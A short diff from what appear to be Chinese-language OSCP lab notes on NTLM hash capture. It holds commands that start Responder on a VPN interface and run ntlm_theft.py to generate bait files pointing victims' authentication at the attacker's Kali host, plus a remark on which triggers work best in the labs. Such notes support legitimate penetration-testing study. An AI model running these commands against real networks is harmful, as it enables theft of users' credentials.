@@ -2221,7 +2221,7 @@ pkill -f responder; sudo systemctl stop smbd nmbd; sudo fuser -k 445/tcp 139/tcp
 sudo responder -I tun0 -v 
 方法一
 
-ntlm_theft.py --generate all --server $IP --filename anyname
+ntlm_theft.py --generate all --server $KALI --filename anyname
 
 
 优先顺序（OSCP 靶场习惯，BROWSE 触发 > 打开触发）：
